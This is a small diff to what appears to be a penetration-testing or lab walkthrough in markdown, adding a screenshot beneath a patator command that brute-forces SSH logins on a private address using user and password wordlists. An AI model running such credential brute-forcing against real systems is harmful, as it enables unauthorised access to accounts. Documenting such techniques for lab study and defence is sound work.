@@ -189,3 +189,6 @@ Run our command in a loop using our user list:
 Using patator vs hydra is much faster and straight forward:
 
 `patator ssh_login host=172.16.10.100 user=FILE0 password=FILE1 0=users2.txt 1=mega_wordlist.txt -x ignore:mesg=’Authentication failed’`
+
+![image](https://user-images.githubusercontent.com/94591811/172072615-ef0e5b92-fa16-4b03-8a98-65ebb89d2b4b.png)
+
